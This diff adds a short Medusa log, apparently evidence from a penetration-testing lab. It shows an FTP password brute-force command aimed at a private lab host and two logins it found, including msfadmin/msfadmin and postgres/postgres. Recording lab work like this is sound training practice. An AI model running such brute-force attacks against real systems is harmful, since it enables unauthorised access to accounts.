@@ -1,0 +1,5 @@
+# Medusa v.2.3 (2026-12-11 11:17:20)
+# medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/passwords.txt -M ftp -t 4 -O evidencias/medusa_ftp.txt 
+2026-12-11 11:17:20 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+2026-12-11 11:17:34 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: postgres Password: postgres [SUCCESS]
+# Medusa has finished (2026-12-11 11:17:48).
